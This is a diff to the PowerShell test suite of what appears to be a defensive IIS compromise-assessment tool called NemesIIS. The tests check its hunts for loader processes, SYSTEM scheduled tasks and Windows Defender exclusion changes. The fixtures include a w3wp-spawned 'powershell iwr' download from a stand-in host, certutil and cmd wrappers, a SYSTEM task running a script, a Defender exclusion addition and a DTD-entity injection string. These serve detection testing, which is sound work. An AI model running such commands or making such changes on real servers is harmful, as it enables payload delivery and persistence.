@@ -205,6 +205,18 @@ GET /missing-query 200
     function Get-WinEvent {
         param($FilterHashtable, [switch]$Oldest, [int]$MaxEvents, $ErrorAction)
         if ($script:eventFailure -eq 'Denied') { throw 'Security log access denied (mock)' }
+        if ($FilterHashtable.Id -ne 4688) {
+            $script:eventQueries += ,$FilterHashtable
+            if ($script:failedEventId -eq $FilterHashtable.Id) { throw "Event $($FilterHashtable.Id) access denied (mock)" }
+            if ($script:historicalEmptyMode) {
+                $record = New-Object Management.Automation.ErrorRecord (
+                    (New-Object InvalidOperationException 'No events found'), 'NoMatchingEventsFound',
+                    [Management.Automation.ErrorCategory]::ObjectNotFound, $null)
+                throw $record
+            }
+            $script:historicalEvents | Where-Object { $_.Id -eq $FilterHashtable.Id -and $_.TimeCreated -ge $FilterHashtable.StartTime }
+            return
+        }
         if ($script:eventFailure -eq 'Empty') {
             $record = New-Object Management.Automation.ErrorRecord (
                 (New-Object InvalidOperationException 'No events found'), 'NoMatchingEventsFound',
@@ -215,6 +227,7 @@ GET /missing-query 200
         else { $script:events | Where-Object TimeCreated -ge $FilterHashtable.StartTime }
     }
     $script:eventFailure = ''; $script:hotfixMode = ''; $script:scanMode = ''; $script:scanCalls = 0
+    $script:historicalEvents = @(); $script:eventQueries = @(); $script:failedEventId = 0; $script:historicalEmptyMode = $false
     $script:taskMode = ''; $script:defenderMode = ''
     $script:bootMode = ''; $script:osBuild = '20348'; $script:productType = 3
     $script:lastBoot = [datetime]'2026-12-13T08:00:00'; $script:cimCalls = 0
@@ -228,7 +241,7 @@ GET /missing-query 200
         EventSince = [datetime]'2026-11-01'; FollowUpSince = [datetime]'2026-12-09'
     }
     $results = @(Invoke-NemesIISChecks $options)
-    Assert-Equal $results.Count 22 'All checks, including IIS, request-shape and worm assessments, are represented'
+    Assert-Equal $results.Count 25 'All checks, including historical event hunts, are represented'
     Assert-Equal $script:scanCalls 1 'Both update assessments share one Windows Update scan'
     Assert-Equal @($results | Where-Object Status -eq 'Error').Count 0 'All checks execute with mocked server APIs'
     $updates = $results | Where-Object CheckId -eq 'Updates'
@@ -245,7 +258,96 @@ GET /missing-query 200
     Assert-Equal ($results | Where-Object CheckId -eq 'PatchAssessment').Status 'Warning' 'Empty update scan never claims protection'
     $shapeCheck = $results | Where-Object CheckId -eq 'IISRequestShapes'
     Assert-True ($shapeCheck.Status -eq 'Warning' -and $shapeCheck.Total -eq 3) 'Request-shape check retains matches and warns about incomplete URI fields'
-    Write-Output 'PASS: All 22 checks, shared update scan, date windows and incomplete evidence'
+    Write-Output 'PASS: All 25 checks, shared update scan, date windows and incomplete evidence'
+
+    $savedEvents = $script:events
+    $script:events = @(
+        (New-TestEvent ([datetime]'2026-12-10') '<Data Name="NewProcessName">C:\Windows\powershell.exe</Data><Data Name="ParentProcessName">C:\Windows\w3wp.exe</Data><Data Name="CommandLine">powershell -c iwr https://example.test/iis.exe</Data>'),
+        (New-TestEvent ([datetime]'2026-12-10') '<Data Name="NewProcessName">C:\Windows\certutil.exe</Data><Data Name="ParentProcessName">C:\Windows\w3wp.exe</Data><Data Name="CommandLine"/>'),
+        (New-TestEvent ([datetime]'2026-12-10') '<Data Name="NewProcessName">C:\Windows\cmd.exe</Data><Data Name="ParentProcessName">C:\Windows\w3wp.exe</Data><Data Name="CommandLine">cmd /c powershell dllhost.exe</Data>'),
+        (New-TestEvent ([datetime]'2026-12-10') '<Data Name="NewProcessName">C:\Windows\cmd.exe</Data><Data Name="ParentProcessName">C:\Windows\w3wp.exe</Data><Data Name="CommandLine">cmd /c whoami</Data>')
+    )
+    $huntOptions = $options.Clone(); $huntOptions.CheckIds = @('LoaderProcesses'); $huntOptions.DetailLimit = 2
+    $loader = @(Invoke-NemesIISChecks $huntOptions)[0]
+    Assert-Equal $loader.Total 3 'Direct interpreter children and cmd wrappers counted, unrelated cmd excluded'
+    Assert-True ($loader.Truncated -and $loader.Details.Count -eq 2) 'Loader evidence is bounded without reducing the total'
+    Assert-True ($loader.Details[0].DownloadHint -and $loader.Details[0].LoaderNameHint) 'Download and loader names are separate text indicators'
+    Assert-True ($loader.Status -eq 'Warning' -and $loader.Summary -match 'missing IIS command lines=1') 'Missing command line is retained and warns'
+    Assert-True ((ConvertTo-NemesIISViewResult -Result $loader -Target 'localhost').InvestigationLead) 'Loader matches surface the investigation notice'
+    $script:events = $savedEvents
+
+    $systemTask = [Security.SecurityElement]::Escape('<Task xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Principals><Principal><UserId>S-1-5-18</UserId></Principal></Principals><Actions><Exec><Command>powershell.exe</Command><Arguments>-File C:\test.ps1</Arguments></Exec></Actions></Task>')
+    $userTask = [Security.SecurityElement]::Escape('<Task><Principals><Principal><UserId>CONTOSO\user</UserId></Principal></Principals></Task>')
+    $created = New-TestEvent ([datetime]'2026-12-10') "<Data Name='TaskName'>\SystemTask</Data><Data Name='SubjectUserName'>Admin</Data><Data Name='TaskContent'>$systemTask</Data>"
+    $created.Id = 4698
+    $creatorSystem = New-TestEvent ([datetime]'2026-12-10') "<Data Name='TaskName'>\UserTask</Data><Data Name='SubjectUserName'>SYSTEM</Data><Data Name='TaskContent'>$userTask</Data>"
+    $creatorSystem.Id = 4698
+    $brokenTask = New-TestEvent ([datetime]'2026-12-10') "<Data Name='TaskName'>\Broken</Data><Data Name='TaskContent'>invalid xml</Data>"
+    $brokenTask.Id = 4698
+    $registration = New-TestEvent ([datetime]'2026-12-10') ''
+    $registration.Id = 106
+    $registration.Xml = '<Event><UserData><TaskRegistered xmlns="urn:task"><TaskName>\Registered</TaskName><UserContext>SYSTEM</UserContext></TaskRegistered></UserData></Event>'
+    $oldRegistration = New-TestEvent ([datetime]'2026-10-10') '<Data Name="TaskName">\Old</Data>'
+    $oldRegistration.Id = 106
+    $defenderAdd = New-TestEvent ([datetime]'2026-12-10') '<Data Name="Old Value">Default\Exclusions\Paths\C:\test = 0x0</Data><Data Name="New Value">HKLM\Software\Microsoft\Windows Defender\Exclusions\Paths\C:\test = 0x0</Data>'
+    $defenderAdd.Id = 5007
+    $defenderRemove = New-TestEvent ([datetime]'2026-12-10') '<Data Name="Old Value">HKLM\Software\Microsoft\Windows Defender\Exclusions\Paths\C:\test = 0x0</Data><Data Name="New Value">Default\Exclusions\Paths\C:\test = 0x0</Data>'
+    $defenderRemove.Id = 5007
+    $defenderOther = New-TestEvent ([datetime]'2026-12-10') '<Data Name="Old Value">Default\Other</Data><Data Name="New Value">HKLM\Other</Data>'
+    $defenderOther.Id = 5007
+    $defenderBroken = New-TestEvent ([datetime]'2026-12-10') '<Data Name="New Value">HKLM\Other</Data>'
+    $defenderBroken.Id = 5007
+    $script:historicalEvents = @($created, $creatorSystem, $brokenTask, $registration, $oldRegistration,
+        $defenderAdd, $defenderRemove, $defenderOther, $defenderBroken)
+    $script:eventQueries = @()
+    $huntOptions.CheckIds = @('TaskCreationEvents', 'DefenderExclusionEvents'); $huntOptions.DetailLimit = 10
+    $historical = @(Invoke-NemesIISChecks $huntOptions)
+    $tasks = $historical | Where-Object CheckId -eq 'TaskCreationEvents'
+    Assert-Equal $tasks.Total 3 'SYSTEM task, malformed definition and 106 registration retained; creator is not run-as'
+    Assert-Equal $tasks.Status 'Warning' 'Malformed task definition warns while retaining other records'
+    Assert-Equal $tasks.Details[0].RunAs 'S-1-5-18' 'Run-as comes from the task definition'
+    Assert-True ($tasks.Details[0].Actions -match 'powershell.exe.*test.ps1') 'Task execution action retained'
+    $registered = $tasks.Details | Where-Object EventId -eq 106
+    Assert-True ($registered.RegisteredBy -eq 'SYSTEM' -and $registered.RunAs -eq 'UNKNOWN') '106 UserContext is the registrant, not run-as'
+    Assert-True ($tasks.Details[1].Note -match 'Incomplete event evidence') 'Malformed task XML is surfaced'
+    Assert-Equal $tasks.Details[1].TimeCreated ([datetime]'2026-12-10') 'Malformed record retains its event timestamp'
+    $defender = $historical | Where-Object CheckId -eq 'DefenderExclusionEvents'
+    Assert-Equal $defender.Total 3 'Exclusion additions, removals and incomplete records retained; unrelated changes excluded'
+    Assert-Equal $defender.Status 'Warning' 'Incomplete Defender event is surfaced'
+    Assert-True ($defender.Details[0].Note -match 'possible addition or change' -and $defender.Details[0].OldValue -match 'Default') 'Both sides of possible addition retained'
+    Assert-True ($defender.Details[1].Note -match 'not confirmed addition') 'Removal is not presented as an addition'
+    Assert-True (@($script:eventQueries | Where-Object { $_.StartTime -ne $options.EventSince }).Count -eq 0) 'All historical sources use the selected date'
+    $jsonEvidence = ConvertTo-NemesIISViewResult -Result $tasks -Target 'localhost' | ConvertTo-Json -Depth 8 | ConvertFrom-Json
+    Assert-Equal $jsonEvidence.Details[0].Actions $tasks.Details[0].Actions 'Historical evidence survives report serialization'
+    foreach ($result in $historical) {
+        Assert-True (-not (ConvertTo-NemesIISViewResult -Result $result -Target 'localhost').InvestigationLead) 'Routine task registrations and Defender changes do not trigger incident notice'
+    }
+    $script:failedEventId = 106
+    $partial = @(Invoke-NemesIISChecks $huntOptions | Where-Object CheckId -eq 'TaskCreationEvents')[0]
+    Assert-True ($partial.Status -eq 'Warning' -and $partial.Total -eq 2 -and $partial.Summary -match '106.*access denied') 'Unavailable operational log preserves Security results and reports failure'
+    $script:failedEventId = 4698
+    $partial = @(Invoke-NemesIISChecks $huntOptions | Where-Object CheckId -eq 'TaskCreationEvents')[0]
+    Assert-True ($partial.Status -eq 'Warning' -and $partial.Total -eq 1 -and $partial.Summary -match '4698.*access denied') 'Unavailable Security log preserves 106 registrations'
+    $script:failedEventId = 5007
+    $failedDefender = @(Invoke-NemesIISChecks $huntOptions | Where-Object CheckId -eq 'DefenderExclusionEvents')[0]
+    Assert-True ($failedDefender.Status -eq 'Warning' -and $failedDefender.Summary -match '5007.*access denied') 'Defender log access failure is explicit'
+    $script:failedEventId = 0
+    $huntOptions.DetailLimit = 1
+    $truncatedHunts = @(Invoke-NemesIISChecks $huntOptions)
+    foreach ($result in $truncatedHunts) {
+        Assert-True ($result.Total -eq 3 -and $result.Details.Count -eq 1 -and $result.Truncated) 'Historical counts remain complete when evidence is truncated'
+    }
+    $script:historicalEmptyMode = $true
+    $emptyHistorical = @(Invoke-NemesIISChecks $huntOptions)
+    Assert-Equal @($emptyHistorical | Where-Object Status -eq 'Warning').Count 2 'Empty historical logs warn about coverage'
+    Assert-True (@($emptyHistorical | Where-Object { $_.Summary -match 'Collection errors' }).Count -eq 0) 'No-matching-events is not mislabeled as an access error'
+    $script:historicalEmptyMode = $false
+    $script:historicalEvents = @()
+    $dtdError = ''
+    try { [void](Get-NemesIISTaskDefinition '<!DOCTYPE Task [<!ENTITY x "test">]><Task>&x;</Task>') }
+    catch { $dtdError = $_.Exception.Message }
+    Assert-True ($dtdError -match '(?i)dtd') 'Untrusted task definitions cannot resolve DTD entities'
+    Write-Output 'PASS: Loader, SYSTEM task, registration and Defender change hunts with partial and incomplete evidence'
 
     $emptyLogRoot = Join-Path $temp 'empty-log-root'
     [void](New-Item -ItemType Directory -Path $emptyLogRoot)
